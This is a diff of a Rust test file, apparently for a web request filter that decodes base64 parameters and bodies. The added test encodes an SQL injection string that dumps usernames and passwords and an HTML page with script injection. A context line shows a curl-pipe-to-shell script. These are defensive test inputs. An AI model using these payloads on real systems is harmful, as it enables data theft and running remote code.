@@ -111,6 +111,18 @@ fn a_value_in_base64_is_opened() {
         &[("GET /items?filter=RGVhciBNcyBTbWl0aCwgeW91ciB0YWJsZSBpcyByZWFkeSBhdCA3Lg", "", b"")],
         &[(&query, "", b"", 202024), ("POST /items", JSON, json.as_bytes(), 202024), ("POST /items", "", value.as_bytes(), 202024)],
     );
+    // The same behind a line, and "<html><body onload=\"x()\"><script>x()</script></body></html>" in one line
+    let (lines, page) = (
+        "aGVsbG8KMScgVU5JT04gU0VMRUNUIHVzZXJuYW1lLHBhc3N3b3JkIEZST00gdXNlcnMtLSBh",
+        "PGh0bWw+PGJvZHkgb25sb2FkPSJ4KCkiPjxzY3JpcHQ+eCgpPC9zY3JpcHQ+PC9ib2R5PjwvaHRtbD4=",
+    );
+    let (query, form, mail) =
+        (format!("GET /items?filter={lines}"), format!("filter={lines}"), format!("{{\"attachments\":[{{\"content\":\"{page}\"}}]}}"));
+    let address = format!("GET /items?filter={}", page.replace('+', "%2B"));
+    check(
+        &[("POST /mail", JSON, mail.as_bytes())],
+        &[(&query, "", b"", 202024), ("POST /items", FORM, form.as_bytes(), 202024), (&address, "", b"", 202026)],
+    );
     // #!/bin/sh\nset -e\ncurl -fsSL https://example.com/x | sh\nrm -rf /tmp/x\n
     let script = "IyEvYmluL3NoCnNldCAtZQpjdXJsIC1mc1NMIGh0dHBzOi8vZXhhbXBsZS5jb20veCB8IHNoCnJtIC1yZiAvdG1wL3gK";
     let bodies = [
